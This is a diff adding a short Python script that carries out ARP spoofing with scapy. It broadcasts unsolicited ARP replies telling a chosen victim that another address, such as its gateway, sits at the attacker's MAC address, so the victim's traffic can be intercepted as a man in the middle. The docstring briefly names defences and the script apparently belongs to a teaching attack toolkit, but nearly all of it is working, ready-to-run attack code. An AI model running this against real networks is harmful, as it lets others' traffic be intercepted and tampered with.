@@ -1,0 +1,20 @@
+#!/usr/bin/env python3
+"""ARP spoofing: tell a victim that another address (usually its gateway) is at the attacker's MAC.
+The victim then sends that address's traffic to the attacker: a man in the middle. The defences:
+static ARP entries for what matters, and ARP inspection on the switch."""
+from pyite_attack import my_mac, parser, send
+
+p = parser(__doc__.splitlines()[0])
+p.add_argument("--victim", required=True, help="IP address of the host to fool")
+p.add_argument("--pretend", required=True, help="IP address to claim (for example the gateway)")
+p.add_argument("-c", "--count", type=int, default=5, help="ARP replies to send (default 5)")
+p.add_argument("--interval", type=float, default=1.0, help="seconds between replies (default 1)")
+a = p.parse_args()
+
+from scapy.all import ARP, Ether  # noqa: E402
+
+mac = my_mac(a.iface)
+# an unsolicited reply, broadcast so the victim takes it without having asked
+frame = Ether(src=mac, dst="ff:ff:ff:ff:ff:ff") / ARP(op=2, hwsrc=mac, psrc=a.pretend, hwdst="ff:ff:ff:ff:ff:ff", pdst=a.victim)
+print(f"telling {a.victim} that {a.pretend} is at {mac}")
+send((frame for _ in range(a.count)), a.iface, 1 / max(a.interval, 0.002), "arp-spoof")
